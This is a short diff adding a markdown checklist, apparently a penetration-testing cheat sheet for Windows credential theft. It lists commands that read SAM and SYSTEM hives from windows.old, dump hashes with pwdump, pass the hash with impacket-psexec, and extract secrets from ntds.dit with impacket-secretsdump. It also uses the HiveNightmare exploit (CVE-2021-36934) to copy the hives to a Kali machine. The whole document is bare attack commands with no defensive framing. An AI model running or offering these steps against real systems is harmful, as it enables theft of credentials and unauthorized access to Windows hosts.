@@ -1,0 +1,13 @@
+ - windows.old
+	 - [ ] `icacls "C:\windows.old\windows\System32\SYSTEM"`
+	 - [ ] `icacls "C:\windows.old\windows\System32\SAM"`
+	 - [ ] `/usr/share/creddump7/pwdump.py SYSTEM SAM`
+	 - [ ] `username:RID:LM-hash:NT-hash:::`
+	 - [ ] `impacket-psexec -hashes :<NT-hash> <user>@<target-ip>`
+- ntds.dit
+	- [ ] `impacket-secretsdump -ntds ntds.dit -system SYSTEM -security SECURITY local`
+- HiveNightmare - CVE-2021-36934 - winPEAS
+	- [ ] https://github.com/GossiTheDog/HiveNightmare
+	- [ ] `.\HiveNightmare.exe`
+	- [ ] `copy SAM-haxx, SECURITY-haxx, SYSTEM-haxx về máy kali`
+	- [ ] `impacket-secretsdump-sam SAM-haxx -system SYSTEM-haxx -security SECURITY-haxx LOCAL`
